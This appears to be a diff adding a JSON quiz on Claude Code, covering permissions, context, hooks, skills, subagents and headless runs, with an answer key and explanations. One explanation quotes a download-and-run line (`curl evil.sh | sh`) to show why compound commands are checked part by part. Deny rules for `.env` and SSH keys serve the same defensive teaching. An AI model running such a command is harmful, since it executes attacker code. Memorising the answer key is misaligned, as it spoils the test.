@@ -1,0 +1,683 @@
+[
+ {
+  "l": "cc-loop",
+  "q": "You type \"fix the login bug\" and Claude answers \"Fixed!\" after editing one file. Nobody ran the tests. Which rewrite of the prompt fixes the real problem?",
+  "options": [
+   "\"Fix the login bug. Do not say fixed unless you are sure.\"",
+   "\"Fix the login bug. Be very careful and make sure it is correct.\"",
+   "\"Fix the login bug quickly, I trust you.\"",
+   "\"Fix the login bug. Run the auth tests and keep going until they pass, and show me the output.\""
+  ],
+  "answer": 3,
+  "whyNot": {
+   "0": "Claude cannot be sure without evidence, and it will sound sure anyway. Give it a check that produces evidence.",
+   "1": "Carefulness is a wish. Without a command to run, \"correct\" is still only the model's opinion.",
+   "2": "Trust is the problem. \"Fixed!\" is a claim, not evidence."
+  },
+  "why": "The agent loop only ends when the model stops asking for tools. If a test, build or linter is part of the task, the loop keeps going until the check passes, and the output is evidence you can read. Design the check, then let the agent work."
+ },
+ {
+  "l": "cc-loop",
+  "q": "You have corrected Claude twice and it is still going the wrong way. What is the best next move?",
+  "options": [
+   "Correct it a third time with more detail",
+   "`/clear`, then start again with a better prompt",
+   "Tell it to forget the earlier attempts",
+   "Wait; it will get there by itself"
+  ],
+  "answer": 1,
+  "whyNot": {
+   "0": "A long thread of failed attempts misleads it. Every wrong turn is still in the window, pulling the model back.",
+   "2": "It cannot selectively forget. Only a fresh context (or a `/rewind`) removes the old attempts.",
+   "3": "Waiting is not a strategy. Press Esc as soon as it heads the wrong way, instead."
+  },
+  "why": "After two failed corrections the context itself is the problem. Start fresh with `/clear` and put what you learned into the new prompt (the file, the check, the constraint). And press **Esc** early rather than late: stopping mid-action is cheap, undoing a 40-file diff is not."
+ },
+ {
+  "l": "cc-loop",
+  "q": "In Claude Code, what is the \"harness\"?",
+  "options": [
+   "The program around the model that runs the requested tools and feeds the results back",
+   "The git repository Claude is working in",
+   "A required test framework",
+   "The model's weights"
+  ],
+  "answer": 0,
+  "whyNot": {
+   "1": "The repo is what it works on, not the harness.",
+   "2": "Tests are one kind of check you give it, not the harness.",
+   "3": "The model is a separate part: it only asks for actions."
+  },
+  "why": "The model asks for an action (\"read this file\", \"run this command\"). The harness checks permissions, performs it and returns the result to the model. The cycle repeats until the model answers without asking for anything. Everything else, from hooks to permissions, is part of the harness."
+ },
+ {
+  "l": "cc-context",
+  "q": "You run `/context` and see `Messages 151k (76%)` and `Largest item: Read build.log (118k tokens), turn 4`. Which habit would have prevented this?",
+  "code": "Context usage: 179k / 200k tokens (90%)\n  Messages         151k  (76%)\nLargest item: Read build.log (118k tokens), turn 4",
+  "options": [
+   "Turn auto memory off",
+   "Increase the context window size in settings",
+   "Ask Claude to grep the log for the error instead of reading the whole file",
+   "Write a longer CLAUDE.md"
+  ],
+  "answer": 2,
+  "whyNot": {
+   "0": "Auto memory is a separate small file. It did not put a 118k-token log into the window.",
+   "1": "The window is fixed by the model. You manage what goes into it.",
+   "3": "A longer CLAUDE.md costs even more context in every session."
+  },
+  "why": "Everything Claude reads stays in the window: one huge log can take more room than the whole conversation. Pull out only what you need (grep, tail, `@` one file), send broad reading to a subagent, and use `/context` to see what fills the window.",
+  "try": "/context"
+ },
+ {
+  "l": "cc-context",
+  "q": "You type `/compact keep the API changes and the test commands`. What does the text after `/compact` do?",
+  "options": [
+   "It is ignored; `/compact` takes no argument",
+   "It is saved to CLAUDE.md",
+   "It tells the summary what to focus on, so those details survive",
+   "It becomes the first message of a new session"
+  ],
+  "answer": 2,
+  "whyNot": {
+   "0": "`/compact` accepts an optional focus. Without one you get a general summary and details may be lost.",
+   "1": "Nothing is written to disk by `/compact`. CLAUDE.md is simply re-read from disk after it.",
+   "3": "It stays in the same session: older turns are replaced by a summary."
+  },
+  "why": "`/compact` replaces older turns with a summary and frees space. A focus instruction steers what the summary keeps (\"the API changes and the test commands\"). Use it when the work continues. When the next task is unrelated, `/clear` is cleaner.",
+  "try": "/compact keep the API changes and the test commands"
+ },
+ {
+  "l": "cc-context",
+  "q": "You run `/clear` after finishing a task. What happens to the previous conversation?",
+  "options": [
+   "It is saved, and `/resume` can find it again",
+   "It is copied into the new conversation as a summary",
+   "It stays in the window but is hidden",
+   "It is deleted for good"
+  ],
+  "answer": 0,
+  "whyNot": {
+   "1": "That is `/compact`. `/clear` really starts empty (CLAUDE.md and tools load as usual).",
+   "2": "Hidden text would still cost tokens. `/clear` frees the window completely.",
+   "3": "Nothing is deleted: only the window is emptied."
+  },
+  "why": "`/clear` starts a fresh conversation with an empty window, which is the best move between unrelated tasks. Name the old session first if you want to find it later (`/clear oauth-migration`), then `/resume` it.",
+  "try": "/clear"
+ },
+ {
+  "l": "cc-context",
+  "q": "You write `@src/` in a prompt. What does Claude receive?",
+  "options": [
+   "A listing of the folder, not the contents of its files",
+   "Only the files that git tracks",
+   "Nothing: `@` only works with single files",
+   "The full text of every file under src"
+  ],
+  "answer": 0,
+  "whyNot": {
+   "1": "Git tracking does not matter for `@`.",
+   "2": "Folders are accepted. They just give a listing.",
+   "3": "That would blow the window. A folder reference gives a directory listing, and big files are capped."
+  },
+  "why": "Point at exact files with `@path` when you know them. For a folder, Claude gets the listing and can open what it needs. Pasting or including whole trees \"for context\" is the habit that fills the window."
+ },
+ {
+  "l": "cc-memory",
+  "q": "You want Claude to know \"my local Postgres runs on port 5433\", but this is only true on your laptop. Where should it go?",
+  "code": "node_modules\n.env\nCLAUDE.local.md",
+  "options": [
+   "`.claude/settings.json`",
+   "`CLAUDE.local.md` in the project, which is git-ignored",
+   "The shared `CLAUDE.md`, committed for everyone",
+   "A hook"
+  ],
+  "answer": 1,
+  "whyNot": {
+   "0": "That file holds permission rules and settings, and it is committed. It is not for notes to Claude.",
+   "2": "Committing it would give every teammate a wrong port.",
+   "3": "Hooks run code at fixed moments. They are not for notes."
+  },
+  "why": "`CLAUDE.local.md` is for personal notes in one project and is meant to stay out of git (the lab's `.gitignore` already lists it). Shared project facts go in `CLAUDE.md`, and personal facts for every project go in `~/.claude/CLAUDE.md`. `/memory` shows which files are loaded.",
+  "try": "!cat .gitignore"
+ },
+ {
+  "l": "cc-memory",
+  "q": "After `/init` Claude says \"Wrote CLAUDE.md (13 lines). Review it, trim it, then commit it.\" Why trim and review?",
+  "options": [
+   "It loads in every session and costs context, so only keep what Claude cannot guess or what differs from defaults",
+   "Untrimmed files are not loaded",
+   "Git rejects commits with CLAUDE.md files that are not trimmed",
+   "Claude refuses to read files that are longer than 13 lines"
+  ],
+  "answer": 0,
+  "whyNot": {
+   "1": "It is loaded either way, which is the problem: every line costs tokens each time.",
+   "2": "Git does not care about file content.",
+   "3": "There is no such limit. The advice is \"under about 200 lines\", because long files get followed less reliably."
+  },
+  "why": "Good CLAUDE.md lines: commands Claude cannot guess (`pnpm test`, not `npm test`), conventions that differ from defaults (money in integer cents), and gotchas. Style guides, API docs and old bug stories belong in rule files with `paths:` or in skills that load on demand.",
+  "try": "/init"
+ },
+ {
+  "l": "cc-memory",
+  "t": "multi",
+  "q": "Which of these belong in a CLAUDE.md? (choose all that apply)",
+  "options": [
+   "The full 60-page API reference",
+   "Money is integer cents, never floats",
+   "A rule that must be enforced every time, such as \"never edit .env\"",
+   "`pnpm test` runs the unit tests (this repo uses pnpm, not npm)"
+  ],
+  "answer": [
+   1,
+   3
+  ],
+  "whyNot": {
+   "0": "Reference material that long fills the window in every session. Put it in a topic file or skill that loads on demand.",
+   "2": "CLAUDE.md is guidance. Something that must happen every time belongs in a hook or a permission rule, even if you also mention it."
+  },
+  "why": "CLAUDE.md is for facts Claude cannot infer and conventions that differ from the defaults. Anything long goes in imports (`@docs/testing.md`), rule files or skills, and anything that must be enforced goes in hooks and permission rules."
+ },
+ {
+  "l": "cc-permissions",
+  "q": "Your settings have no rule that mentions `.env`. You run `check \"Read(.env)\"` and the answer is ALLOW. What do you add to stop Claude from reading secrets?",
+  "options": [
+   "An ask rule: `ask: [\"Read(.env)\"]`",
+   "A line in CLAUDE.md saying not to read it",
+   "A deny rule: `deny: [\"Read(.env)\"]`",
+   "An allow rule: `allow: [\"Read(.env)\"]`"
+  ],
+  "answer": 2,
+  "whyNot": {
+   "0": "Ask would prompt each time, and a prompt you click through after an hour is how secrets leak. Deny is for secrets.",
+   "1": "CLAUDE.md is guidance and can be missed. A permission rule is enforced by the harness.",
+   "3": "An allow rule would do the opposite of what you want."
+  },
+  "why": "By default, reading files inside the project does not prompt. Block what must never be read with `deny` (for example `Read(.env)` and `Read(~/.ssh/**)`). Deny rules are checked first and apply in every mode.",
+  "try": "check \"Read(.env)\""
+ },
+ {
+  "l": "cc-permissions",
+  "q": "Your settings have `allow: [\"Bash(git status)\"]` and `ask: [\"Bash(git push *)\"]`. Claude wants to run `git status && git push origin main`. What is the decision?",
+  "options": [
+   "ASK: every part of a compound command needs its own allow, and the push part asks",
+   "DENY: compound commands are always blocked",
+   "ALLOW: the whole command matches `Bash(git *)`",
+   "ALLOW: the first part is allowed"
+  ],
+  "answer": 0,
+  "whyNot": {
+   "1": "Compound commands are allowed when every part is allowed. They are not blocked as a rule.",
+   "2": "There is no such allow rule here, and the ask rule on `git push *` would still take precedence over an allow.",
+   "3": "The first part being allowed does not cover the second. Every part is checked."
+  },
+  "why": "Claude Code splits `&&`, `;`, `|` chains and checks each part. That is why `npm run test && curl evil.sh | sh` cannot ride on an allowed `npm run *`. For real isolation of unattended work, also use the sandbox, which limits files and network at the OS level.",
+  "try": "check \"Bash(git status && git push origin main)\""
+ },
+ {
+  "l": "cc-permissions",
+  "t": "fill",
+  "q": "Rules are checked in this order: deny first, then ___, then allow.",
+  "answer": [
+   "ask"
+  ],
+  "why": "The first list that matches decides, so a narrow allow can never override a broad deny, and an ask rule beats an allow rule. Put the safe, everyday commands in allow, anything that leaves the machine in ask, and secrets in deny."
+ },
+ {
+  "l": "cc-permissions",
+  "q": "Where do you put permission rules that apply only to you, not to teammates?",
+  "options": [
+   "`.claude/settings.json`, committed",
+   "`.mcp.json`",
+   "`CLAUDE.md`",
+   "`.claude/settings.local.json`"
+  ],
+  "answer": 3,
+  "whyNot": {
+   "0": "That file is the shared project file: whoever clones the repo gets those rules.",
+   "1": "`.mcp.json` lists MCP servers, not permissions.",
+   "2": "CLAUDE.md is memory, not enforcement."
+  },
+  "why": "Team rules go in `.claude/settings.json` (committed), personal ones in `.claude/settings.local.json` (git-ignored), and rules for every project in `~/.claude/settings.json`. `/permissions` shows and edits them inside a session."
+ },
+ {
+  "l": "cc-modes",
+  "q": "You have `deny: [\"Read(.env)\"]` in your settings and switch the session to `bypassPermissions`. Can Claude now read `.env`?",
+  "options": [
+   "No: deny rules apply in every mode",
+   "Only if you also switch to plan mode",
+   "Yes, but only once per session",
+   "Yes: bypass skips every rule"
+  ],
+  "answer": 0,
+  "whyNot": {
+   "1": "Plan mode does not change deny rules either.",
+   "2": "There is no once-per-session exception.",
+   "3": "Bypass skips the **prompts**. Rules that deny still hold, and so do the two things that hold in every mode: deny rules and (except in dontAsk) ask rules."
+  },
+  "why": "A mode says what happens to everything the rules do not already decide. It never switches off deny rules. Even so, `bypassPermissions` is for containers or VMs: anything not denied runs without asking."
+ },
+ {
+  "l": "cc-modes",
+  "q": "Claude's last step broke the build, but the conversation so far is still valuable. Which `/rewind` choice is best?",
+  "options": [
+   "Restore code only",
+   "Summarize from here",
+   "Restore code and conversation",
+   "Restore conversation only"
+  ],
+  "answer": 0,
+  "whyNot": {
+   "1": "Summarize shrinks the history but leaves the broken code.",
+   "2": "That also throws away the conversation you want to keep.",
+   "3": "The conversation is fine. Rewinding it would not fix the build."
+  },
+  "why": "`/rewind` (or Esc twice) offers: restore code and conversation, conversation only, code only, or summarize from here. Checkpoints are local undo for Claude's edits, not version control, so commit when a step works."
+ },
+ {
+  "l": "cc-modes",
+  "q": "Which mode researches and proposes a plan, and leaves edits until you approve?",
+  "options": [
+   "default",
+   "acceptEdits",
+   "dontAsk",
+   "plan"
+  ],
+  "answer": 3,
+  "whyNot": {
+   "0": "default asks before edits and commands, but does not make a plan first.",
+   "1": "acceptEdits accepts file edits and simple file commands in the project without asking.",
+   "2": "dontAsk denies anything that would need a prompt. It is for unattended runs."
+  },
+  "why": "Use plan mode (Shift+Tab, `/plan` or `claude --permission-mode plan`) for anything bigger than a few files. Read the plan like a design doc, then build in acceptEdits with a check to run, one step per prompt, so each checkpoint is a clean undo point."
+ },
+ {
+  "l": "cc-modes",
+  "q": "Which mode should only be used inside a container or VM?",
+  "options": [
+   "acceptEdits",
+   "bypassPermissions",
+   "default",
+   "plan"
+  ],
+  "answer": 1,
+  "whyNot": {
+   "0": "acceptEdits is limited to edits and simple file commands in the project.",
+   "2": "Default asks before edits and commands.",
+   "3": "Plan mode is read-and-propose. It is safe on your own machine."
+  },
+  "why": "`bypassPermissions` skips prompts entirely, so a mistake or a prompt injection can run any command. A throwaway container or VM limits the damage. For laptops, use narrow allow rules, or the sandbox."
+ },
+ {
+  "l": "cc-hooks",
+  "t": "fill",
+  "q": "A PreToolUse hook script wants to block the tool call and send a reason to Claude on stderr. Which exit code does it use?",
+  "answer": [
+   "2"
+  ],
+  "pre": "echo \"No edits to .env\" >&2; exit ",
+  "why": "Exit code 2 means \"block, and give stderr to Claude as the reason\". Exit 0 lets the call go ahead, and other non-zero codes are non-blocking errors (hooks fail open by default). Remember `echo \"reason\" >&2; exit 2`."
+ },
+ {
+  "l": "cc-hooks",
+  "q": "A PreToolUse hook exits 0 and prints this JSON. What happens?",
+  "code": "{\"hookSpecificOutput\": {\"hookEventName\": \"PreToolUse\", \"permissionDecision\": \"deny\", \"permissionDecisionReason\": \"Do not edit .env\"}}",
+  "options": [
+   "The tool call is denied, and the reason is given to Claude",
+   "Claude Code asks the user to decide",
+   "The tool call is allowed",
+   "The hook is ignored because exit code 0 means success"
+  ],
+  "answer": 0,
+  "whyNot": {
+   "1": "`ask` would do that. This decision is `deny`.",
+   "2": "The `permissionDecision` is `deny`. The JSON style is an alternative to exit code 2.",
+   "3": "With JSON output, the decision in the JSON counts, not just the exit code."
+  },
+  "why": "A hook can block with exit 2 and stderr, or exit 0 with a JSON decision. Choose one style per hook, since mixing them is confusing. The JSON route can also `allow` or `ask`."
+ },
+ {
+  "l": "cc-hooks",
+  "t": "multi",
+  "q": "Where can hooks be defined? (choose all that apply)",
+  "options": [
+   "`CLAUDE.md`",
+   "`package.json` scripts",
+   "A plugin",
+   "`settings.json` (user, project or local)",
+   "Skill or subagent front matter"
+  ],
+  "answer": [
+   2,
+   3,
+   4
+  ],
+  "whyNot": {
+   "0": "CLAUDE.md is guidance for the model. Hooks are code run by the harness, so they cannot live in a memory file.",
+   "1": "`package.json` scripts are not read by Claude Code for hooks."
+  },
+  "why": "Hooks are configured in settings files, shipped in plugins, or attached to a skill or agent. Each event holds matcher groups (`Edit|Write` is an exact list; anything with other characters is a regex), and `/hooks` lists what is configured."
+ },
+ {
+  "l": "cc-skills",
+  "q": "`/deploy staging` fails with \"Unknown command: /deploy\", though `.claude/skills/deploy.md` exists. What is wrong?",
+  "options": [
+   "The file needs the `.skill` extension",
+   "A skill must be a folder with a `SKILL.md`: `.claude/skills/deploy/SKILL.md`",
+   "You must restart your computer",
+   "Skills only work in `~/.claude/skills`"
+  ],
+  "answer": 1,
+  "whyNot": {
+   "0": "The name must be `SKILL.md` inside a folder named after the skill.",
+   "2": "Nothing needs rebooting. Fix the layout and the skill is found.",
+   "3": "Project skills in `.claude/skills` work. The layout is the problem."
+  },
+  "why": "A skill is a folder: `.claude/skills/<name>/SKILL.md`, with front matter and instructions, plus any helper files. The folder name becomes the slash command. (Older `.claude/commands/*.md` files still work as commands.)",
+  "try": "/deploy staging"
+ },
+ {
+  "l": "cc-skills",
+  "q": "The body of the release skill contains the line shown above. When does that shell command run?",
+  "code": "!`git log --oneline v1.3.0..HEAD`",
+  "options": [
+   "After Claude finishes the task, as a check",
+   "Before Claude sees the prompt: its output is pasted into the text",
+   "Never: it is just a comment",
+   "Only when Claude decides it needs the log"
+  ],
+  "answer": 1,
+  "whyNot": {
+   "0": "It is not a post-step. The result becomes part of what Claude receives.",
+   "2": "The `!` followed by backticks is shell injection, which runs the command.",
+   "3": "It runs every time the skill runs, whether Claude wants it or not. It is not a tool call."
+  },
+  "why": "Shell injection runs the command when the skill is invoked and replaces the line with its output, and `$ARGUMENTS` is replaced with what you typed after the skill name. So Claude receives a prompt with the real commit list already in it.",
+  "try": "/release 1.4.0"
+ },
+ {
+  "l": "cc-skills",
+  "q": "A skill's description is \"Helps with releases\" and its SKILL.md has 900 lines. What is the best fix?",
+  "options": [
+   "Set `context: fork` so it loads less",
+   "Say what it does and when to use it, and move reference material into separate files in the skill folder",
+   "Make the description longer than SKILL.md",
+   "Move everything into CLAUDE.md"
+  ],
+  "answer": 1,
+  "whyNot": {
+   "0": "`context: fork` runs the skill in a subagent with a clean window. It does not shrink the skill.",
+   "2": "The description sits in context in every session. It should be a short, precise trigger, not an essay.",
+   "3": "CLAUDE.md loads in every session, which is the opposite of on demand."
+  },
+  "why": "The description decides when Claude loads a skill, so name the task and the trigger (\"Cut a release: changelog and version bump. Use when the user asks to release a version\"). Keep SKILL.md under about 500 lines and link to files that load only when needed."
+ },
+ {
+  "l": "cc-subagents",
+  "q": "Which built-in subagent is a fast, read-only searcher?",
+  "options": [
+   "Plan",
+   "Explore",
+   "general-purpose",
+   "Bash"
+  ],
+  "answer": 1,
+  "whyNot": {
+   "0": "Plan researches in plan mode to support a plan. It is not the quick read-only search agent.",
+   "2": "general-purpose can do any multi-step task, including edits.",
+   "3": "There is no built-in subagent called Bash."
+  },
+  "why": "The built-ins are **Explore** (fast, read-only search), **Plan** (research in plan mode) and **general-purpose** (any multi-step task). You can also define your own in `.claude/agents/`."
+ },
+ {
+  "l": "cc-subagents",
+  "q": "Which front matter fields does a subagent file in `.claude/agents/` require?",
+  "options": [
+   "All of name, description, tools and model",
+   "`description` and `model`",
+   "`name` and `tools`",
+   "`name` and `description`"
+  ],
+  "answer": 3,
+  "whyNot": {
+   "0": "Only `name` and `description` are required.",
+   "1": "`model` is optional (pick a cheaper one for simple work), and `name` is required.",
+   "2": "`tools` is optional. Limit it to what the job needs, but it is not required."
+  },
+  "why": "The description tells Claude when to delegate, so make it specific. Limit `tools` to what the agent needs, and choose a cheaper `model` for simple jobs. Run a whole session as one with `claude --agent <name>`."
+ },
+ {
+  "l": "cc-subagents",
+  "q": "You split a 300-file search across 3 parallel subagents instead of 1. What do you get?",
+  "options": [
+   "Exactly the same cost and speed",
+   "Faster results, but more total tokens used",
+   "The same speed and fewer tokens",
+   "Slower results, but fewer tokens"
+  ],
+  "answer": 1,
+  "whyNot": {
+   "0": "Total tokens add up across the three windows, so the cost goes up.",
+   "2": "Parallelism does not reduce the work. Each subagent starts with a fresh window and some overhead.",
+   "3": "It is faster, not slower, as the work runs side by side."
+  },
+  "why": "A subagent keeps your main window small: only its final answer comes back. Parallel subagents add speed at the price of more total tokens. Use them when the speed or the isolation is worth it."
+ },
+ {
+  "l": "cc-subagents",
+  "t": "fill",
+  "q": "Complete the flag that runs a whole session as one of your subagent definitions: `claude ___ security-reviewer`",
+  "answer": [
+   "--agent"
+  ],
+  "why": "`claude --agent security-reviewer` runs the session as that agent, with its tools, model and instructions. For a single run you can define agents inline with `--agents '{…}'`, and from inside a session you ask for one by name."
+ },
+ {
+  "l": "cc-plugins",
+  "q": "`claude plugin details db-kit` shows `MCP postgres` and `Projected context cost: ~3k tokens per session`. What should you do before enabling it?",
+  "options": [
+   "Read what its MCP server (and any hooks) will run, since they execute code on your machine",
+   "Disable context cost warnings",
+   "Install it at user scope so it works everywhere",
+   "Nothing: plugins are sandboxed"
+  ],
+  "answer": 0,
+  "whyNot": {
+   "1": "The cost is the point of the check. Weigh it against what you get.",
+   "2": "User scope adds it to every session in every repo, and the cost with it. Install at project scope what the project needs.",
+   "3": "Hooks and MCP servers in a plugin run code on your machine, like any dependency."
+  },
+  "why": "`details` lists the skills, agents, hooks and MCP servers a plugin brings, and its cost per session. Install at project scope what a project needs, disable what you do not use, and treat plugin hooks and MCP servers as dependencies you have read.",
+  "try": "claude plugin details db-kit"
+ },
+ {
+  "l": "cc-plugins",
+  "q": "You are building a plugin and want to try it for one session without installing it. Which command?",
+  "options": [
+   "`claude --plugin-dir ./my-plugin`",
+   "`claude plugin marketplace add ./my-plugin`",
+   "`claude plugin validate ./my-plugin`",
+   "`claude plugin install ./my-plugin`"
+  ],
+  "answer": 0,
+  "whyNot": {
+   "1": "A marketplace is a catalog of plugins. Adding it does not load a plugin for this session.",
+   "2": "`validate` checks the manifest and files, but it does not load the plugin.",
+   "3": "Installing records it in settings. You asked for something temporary."
+  },
+  "why": "`--plugin-dir` loads a plugin from a folder for this session only. Run `claude plugin validate` first to catch manifest mistakes, and `claude plugin init` scaffolds a new one.",
+  "try": "claude --plugin-dir ./my-plugin"
+ },
+ {
+  "l": "cc-plugins",
+  "q": "A plugin `pr-review` ships a skill `review-pr`. How do you run it?",
+  "options": [
+   "`/pr-review:review-pr`",
+   "`/review-pr` only",
+   "`claude run pr-review/review-pr`",
+   "`/plugin pr-review review-pr`"
+  ],
+  "answer": 0,
+  "whyNot": {
+   "1": "Plugin skills are namespaced by plugin name, so two plugins cannot clash on a short name.",
+   "2": "There is no `claude run` command for that.",
+   "3": "There is no `/plugin` command for running skills."
+  },
+  "why": "Plugin skills run as `/<plugin>:<skill>`. The plugin's name comes from `.claude-plugin/plugin.json`. After a project-scope install, teammates get the plugin once they trust the repo, since the install is recorded in `.claude/settings.json`."
+ },
+ {
+  "l": "cc-headless",
+  "q": "You run this and get the output below, with exit code 0. What happened?",
+  "code": "claude -p \"fix the lint errors\" --output-format json | jq '.permission_denials'\n[ {\"tool_name\": \"Edit\", ...}, {\"tool_name\": \"Bash\", \"tool_input\": {\"command\": \"npm run lint\"}} ]",
+  "options": [
+   "Nothing was pre-approved, so both tool calls were denied. Add `--allowedTools \"Edit\" \"Bash(npm run lint)\"`",
+   "Claude crashed",
+   "The fix worked, and these are its changes",
+   "The lint errors were already fixed"
+  ],
+  "answer": 0,
+  "whyNot": {
+   "1": "A crash would give a non-zero code or `is_error: true`.",
+   "2": "The entries are denials: `permission_denials` lists tool calls that were refused.",
+   "3": "Nothing was fixed. The tools Claude needed were refused."
+  },
+  "why": "In headless mode nobody can click Allow, so anything not pre-approved is denied and the run still exits 0. Always parse the JSON and check `is_error` and `permission_denials`, and pre-approve only what the job needs.",
+  "try": "claude -p \"fix the lint errors\" --output-format json | jq '.permission_denials'"
+ },
+ {
+  "l": "cc-headless",
+  "q": "You add `--json-schema` to a `claude -p ... --output-format json` call. Where is the validated object?",
+  "options": [
+   "In a file named `schema.out`",
+   "In `.result`, as a string",
+   "In `.structured_output` of the JSON result",
+   "In `.session_id`"
+  ],
+  "answer": 2,
+  "whyNot": {
+   "0": "Nothing is written to files. It all comes back in the JSON object.",
+   "1": "`.result` is the plain answer text. The schema-checked answer has its own field.",
+   "3": "`session_id` identifies the session so you can resume it."
+  },
+  "why": "With `--json-schema`, the answer is validated against your schema and returned as `structured_output`, which a script can trust (`jq '.structured_output.severity'`). The same object also has `result`, `session_id`, `total_cost_usd`, `is_error` and `permission_denials`.",
+  "try": "claude -p \"triage this bug report\" --output-format json --json-schema '{\"type\":\"object\",\"properties\":{\"severity\":{\"type\":\"string\"},\"area\":{\"type\":\"string\"}},\"required\":[\"severity\",\"area\"]}' | jq '.structured_output'"
+ },
+ {
+  "l": "cc-headless",
+  "q": "A teammate suggests `claude -p \"hi\" --max-tokens 10` to keep a run cheap. What happens?",
+  "options": [
+   "It switches to a smaller model",
+   "It works and caps the reply at 10 tokens",
+   "Claude Code rejects it: unknown option `--max-tokens`; cap cost with `--max-budget-usd`",
+   "It works but is ignored"
+  ],
+  "answer": 2,
+  "whyNot": {
+   "0": "Choosing a model is `--model`.",
+   "1": "There is no such flag in the CLI.",
+   "3": "An unknown flag is an error, not silently ignored."
+  },
+  "why": "Real cost controls are `--max-budget-usd`, a cheaper `--model`, a focused prompt and fewer tools. When unsure whether a flag exists, check `claude --help` instead of guessing.",
+  "try": "claude -p \"hi\" --max-tokens 10"
+ },
+ {
+  "l": "cc-headless",
+  "t": "fill",
+  "q": "Complete the flag that stops a headless run once it has spent about 2 US dollars: `claude -p \"...\" --___ 2`",
+  "answer": [
+   "max-budget-usd",
+   "--max-budget-usd"
+  ],
+  "pre": "claude -p \"fix the lint errors\" --",
+  "post": " 2",
+  "why": "`--max-budget-usd` caps spend for a run. Together with a narrow `--allowedTools` list and a check on `is_error`, it keeps an unattended job predictable."
+ },
+ {
+  "l": "cc-headless",
+  "q": "Why does `claude -p --allowedTools \"Edit\" \"Bash(npm run lint)\" \"fix the lint errors\"` misbehave?",
+  "options": [
+   "Quotes are not allowed in tool names",
+   "The prompt must be before `-p`",
+   "`--allowedTools` takes several values, so the prompt is read as one more tool name",
+   "`--allowedTools` can only take one value"
+  ],
+  "answer": 2,
+  "whyNot": {
+   "0": "Quoting is fine. `Bash(npm run lint)` has to be quoted because of the parentheses and spaces.",
+   "1": "`-p` takes the prompt as its argument. The order issue is where the list ends.",
+   "3": "It takes several values, which is exactly what swallows the prompt."
+  },
+  "why": "The flag keeps reading values until another flag starts. Write the prompt first (`claude -p \"fix the lint errors\" --allowedTools \"Edit\" \"Bash(npm run lint)\"`) or end the list with another flag such as `--output-format json`."
+ },
+ {
+  "l": "cc-parallel",
+  "q": "You run `claude --bg \"update the README badges\"`. What does it do?",
+  "options": [
+   "Runs Claude in the foreground and blocks the terminal until it finishes",
+   "Starts a background session and returns your prompt at once; check it with `claude logs <id>` or `claude attach <id>`",
+   "Queues the task until you log out",
+   "Opens a worktree for it"
+  ],
+  "answer": 1,
+  "whyNot": {
+   "0": "That is the normal interactive session. `--bg` is for fire-and-forget work.",
+   "2": "It starts right away. It just does not hold your terminal.",
+   "3": "A worktree is made by `-w`. `--bg` is about where the session runs, not where its files live."
+  },
+  "why": "Background sessions are for tasks you do not need to watch. The command prints an id (like `a1b2c3`), and `claude logs`, `attach`, `stop` and `agents` manage them. `claude agents --json` lists them for scripts.",
+  "try": "claude --bg \"update the README badges\""
+ },
+ {
+  "l": "cc-parallel",
+  "q": "Two Claude sessions work in the same folder and both edit `src/server.ts` and run tests. What is the proper fix?",
+  "options": [
+   "Tell them in the prompt to take turns",
+   "Run both in plan mode",
+   "Clone the repo twice and copy files by hand",
+   "Give each its own git worktree: `claude -w auth` and `claude -w billing`"
+  ],
+  "answer": 3,
+  "whyNot": {
+   "0": "The sessions cannot see each other, so they cannot take turns.",
+   "1": "Plan mode does not isolate files. Once they build, they would still collide.",
+   "2": "It works, but a worktree gives the same isolation, shares one `.git` and merges back easily."
+  },
+  "why": "A worktree is a second checkout of the same repo on its own branch. `claude -w auth` creates `.claude/worktrees/auth` and starts the session there, so each agent has its own files and branch. Merge or open a PR from each branch when it is done.",
+  "try": "claude -w auth"
+ },
+ {
+  "l": "cc-parallel",
+  "q": "Who can trigger `anthropics/claude-code-action` by mentioning `@claude` in a comment, by default?",
+  "options": [
+   "Only users with write access to the repository",
+   "Only bots",
+   "Only the repository owner",
+   "Anyone who can comment"
+  ],
+  "answer": 0,
+  "whyNot": {
+   "1": "Bots are not the trigger. People with write access are.",
+   "2": "Collaborators with write access can trigger it too, not just the owner.",
+   "3": "That would let any stranger run an agent with your secrets. By default the action is limited."
+  },
+  "why": "Because the agent runs with your workflow's permissions and secrets, the action only responds to users with write access by default. Pass CLI options with `claude_args` (for example `--allowedTools`), and set up quickly with `/install-github-app`."
+ },
+ {
+  "l": "cc-parallel",
+  "q": "Where do you pass options like `--model` or `--allowedTools` to the Claude GitHub Action?",
+  "options": [
+   "You cannot; the action has fixed options",
+   "In a `.claude/args` file",
+   "As environment variables named `CLAUDE_FLAGS`",
+   "In the `claude_args` input"
+  ],
+  "answer": 3,
+  "whyNot": {
+   "0": "The action forwards CLI options through one input.",
+   "1": "There is no such file.",
+   "2": "There is no such variable. The action takes inputs."
+  },
+  "why": "`claude_args` passes CLI options to Claude Code, for example `claude_args: \"--model sonnet --allowedTools Edit\"`. Use `prompt` for an automation that runs without a mention (such as on a schedule), and keep the allowed tools as narrow as in any headless run."
+ }
+]
